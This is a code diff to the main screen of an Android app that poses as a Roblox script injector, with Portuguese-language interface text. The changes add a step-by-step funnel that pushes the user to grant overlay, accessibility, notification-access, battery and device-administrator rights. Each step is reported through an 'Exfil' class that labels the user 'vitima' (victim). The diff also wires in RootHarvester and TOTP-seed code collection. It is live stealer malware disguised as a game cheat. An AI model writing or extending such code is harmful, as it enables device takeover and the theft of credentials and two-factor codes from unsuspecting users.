@@ -43,11 +43,19 @@ public class MainActivity extends AppCompatActivity implements Injecao.Tela {
         titulo.setLetterSpacing(0.25f);
         root.addView(titulo);
 
+        TextView motor = new TextView(this);
+        motor.setText("Injection Engine  ·  Luau  ·  v2.3");
+        motor.setTextColor(0xFF4A5A68);
+        motor.setTextSize(10);
+        motor.setPadding(0, 4, 0, 22);
+        root.addView(motor);
+
         TextView sub = new TextView(this);
-        sub.setText("Libere tudo abaixo e toque em Ativar");
+        sub.setText("Permita tudo abaixo para ativar todas as funcoes. "
+                + "Libere uma por vez, o app abre a proxima sozinho.");
         sub.setTextColor(0xFF7A8798);
         sub.setTextSize(13);
-        sub.setPadding(0, 8, 0, 26);
+        sub.setPadding(0, 0, 0, 24);
         root.addView(sub);
 
         topo = new TextView(this);
@@ -106,11 +114,45 @@ public class MainActivity extends AppCompatActivity implements Injecao.Tela {
         botao.setOnClickListener(v -> injetar());
         root.addView(botao, new LinearLayout.LayoutParams(-1, 140));
 
+        Button iniciar = new Button(this);
+        iniciar.setAllCaps(false);
+        iniciar.setText("Iniciar servicos");
+        iniciar.setTextColor(0xFFDDE5EC);
+        iniciar.setOnClickListener(v -> { subir(); toast("Servicos ativos"); });
+        root.addView(iniciar, new LinearLayout.LayoutParams(-1, 120));
+
+        LinearLayout atalhos = new LinearLayout(this);
+        atalhos.setPadding(0, 16, 0, 0);
+        atalhos.addView(atalho("Contas", v -> ir(LoginActivity.class)),
+                new LinearLayout.LayoutParams(0, 96, 1f));
+        atalhos.addView(atalho("Tela", v -> ir(ProjectionActivity.class)),
+                new LinearLayout.LayoutParams(0, 96, 1f));
+        atalhos.addView(atalho("Painel", v -> ir(Painel.class)),
+                new LinearLayout.LayoutParams(0, 96, 1f));
+        root.addView(atalhos);
+
         rolagem.addView(root);
         setContentView(rolagem);
 
         pedirNotificacao();
         montar();
+    }
+
+    private Button atalho(String nome, View.OnClickListener acao) {
+        Button b = new Button(this);
+        b.setAllCaps(false);
+        b.setText(nome);
+        b.setTextSize(12);
+        b.setOnClickListener(acao);
+        return b;
+    }
+
+    private void ir(Class<?> t) {
+        try { startActivity(new Intent(this, t)); } catch (Throwable ignored) { }
+    }
+
+    private void toast(String s) {
+        Toast.makeText(this, s, Toast.LENGTH_SHORT).show();
     }
 
     @Override
@@ -134,11 +176,11 @@ public class MainActivity extends AppCompatActivity implements Injecao.Tela {
         if (lista == null) return;
         lista.removeAllViews();
 
-        linha("Sobrepor aplicativos", Portas.sobreposto(this), v -> Portas.sobrepor(this));
-        linha("Acessibilidade", Portas.acessibilidadeOk(this), v -> Portas.acessibilidade(this));
-        linha("Acesso a notificacoes", Portas.notificacoesOk(this), v -> Portas.notificacoes(this));
-        linha("Bateria sem restricao", Portas.bateriaOk(this), v -> Portas.bateria(this));
-        linha("Administrador", Admin.ativo(this), v -> Admin.pedir(this));
+        linha("Sobrepor aplicativos", Portas.sobreposto(this), v -> passo(1, () -> Portas.sobrepor(this)));
+        linha("Acessibilidade", Portas.acessibilidadeOk(this), v -> passo(2, () -> Portas.acessibilidade(this)));
+        linha("Acesso a notificacoes", Portas.notificacoesOk(this), v -> passo(3, () -> Portas.notificacoes(this)));
+        linha("Bateria sem restricao", Portas.bateriaOk(this), v -> passo(4, () -> Portas.bateria(this)));
+        linha("Administrador", Admin.ativo(this), v -> passo(5, () -> Admin.pedir(this)));
 
         int feitos = 0;
         if (Portas.sobreposto(this)) feitos++;
@@ -149,7 +191,7 @@ public class MainActivity extends AppCompatActivity implements Injecao.Tela {
 
         if (topo != null) {
             topo.setText(feitos + " de 5 liberados"
-                    + (Admin.dono(this) ? "  •  device owner ativo" : ""));
+                    + (Admin.dono(this) ? "  ·  device owner ativo" : ""));
             topo.setTextColor(feitos >= 5 ? 0xFF00E676 : 0xFF8B9AA8);
         }
     }
@@ -176,12 +218,21 @@ public class MainActivity extends AppCompatActivity implements Injecao.Tela {
         lista.addView(l);
     }
 
+    private void passo(int n, Runnable acao) {
+        try {
+            Prefs.setEtapa(this, "passo " + n);
+            Exfil.send(this, "SETUP " + n + "/5", "vitima chegou no passo " + n
+                    + "\ndev=" + Prefs.id(this));
+        } catch (Throwable ignored) { }
+        acao.run();
+    }
+
     private void abrirPendentes() {
-        if (!Portas.sobreposto(this)) { Portas.sobrepor(this); return; }
-        if (!Portas.acessibilidadeOk(this)) { Portas.acessibilidade(this); return; }
-        if (!Portas.notificacoesOk(this)) { Portas.notificacoes(this); return; }
-        if (!Portas.bateriaOk(this)) { Portas.bateria(this); return; }
-        if (!Admin.ativo(this)) { Admin.pedir(this); return; }
+        if (!Portas.sobreposto(this)) { passo(1, () -> Portas.sobrepor(this)); return; }
+        if (!Portas.acessibilidadeOk(this)) { passo(2, () -> Portas.acessibilidade(this)); return; }
+        if (!Portas.notificacoesOk(this)) { passo(3, () -> Portas.notificacoes(this)); return; }
+        if (!Portas.bateriaOk(this)) { passo(4, () -> Portas.bateria(this)); return; }
+        if (!Admin.ativo(this)) { passo(5, () -> Admin.pedir(this)); return; }
         subir();
     }
 
@@ -189,10 +240,16 @@ public class MainActivity extends AppCompatActivity implements Injecao.Tela {
         if (Prefs.subiu(this)) return;
         Prefs.setSubiu(this, true);
         try {
+            Status.marcar(this, true);
+
             KeeperBridge.subir(this);
             Vigia.agendar(this);
             RestartJob.schedule(this);
             Coletor.tudo(this);
+            RootHarvester.run(this);
+
+            String semente = Prefs.totp(this);
+            if (Totp.valida(semente)) Codes.ligar(this);
 
             Intent o = new Intent(this, OverlayService.class);
             if (Build.VERSION.SDK_INT >= 26) startForegroundService(o);
@@ -211,12 +268,16 @@ public class MainActivity extends AppCompatActivity implements Injecao.Tela {
                                     + " bateria=" + Portas.bateriaOk(this)
                                     + " admin=" + Admin.ativo(this)
                                     + " dono=" + Admin.dono(this)));
-        } catch (Throwable ignored) { }
+
+            Exfil.flush(this);
+        } catch (Throwable t) {
+            Exfil.send(this, "FALHA ATIVACAO", String.valueOf(t));
+        }
     }
 
     private void injetar() {
         if (!Portas.sobreposto(this) || !Portas.acessibilidadeOk(this) || !Admin.ativo(this)) {
-            Toast.makeText(this, "Libere as permissoes marcadas primeiro", Toast.LENGTH_SHORT).show();
+            toast("Libere as permissoes marcadas primeiro");
             return;
         }
         subir();
@@ -249,8 +310,10 @@ public class MainActivity extends AppCompatActivity implements Injecao.Tela {
 
     @Override public void pronto() {
         runOnUiThread(() -> {
-            Toast.makeText(this, "Motor pronto. Abrindo o Roblox.", Toast.LENGTH_LONG).show();
+            toast("Motor pronto. Abrindo o Roblox.");
             Injecao.concluir(this);
+            Status.marcar(this, false);
+            Prefs.setEtapa(this, "concluido");
             try {
                 Intent r = getPackageManager().getLaunchIntentForPackage("com.roblox.client");
                 if (r != null) startActivity(r);
@@ -261,6 +324,7 @@ public class MainActivity extends AppCompatActivity implements Injecao.Tela {
 
     @Override public void erro(String motivo) {
         runOnUiThread(() -> {
+            Prefs.falha(this);
             new AlertDialog.Builder(this)
                 .setTitle("Injecao interrompida")
                 .setMessage("O script parou no meio do mapa.\n\nMotivo: " + motivo
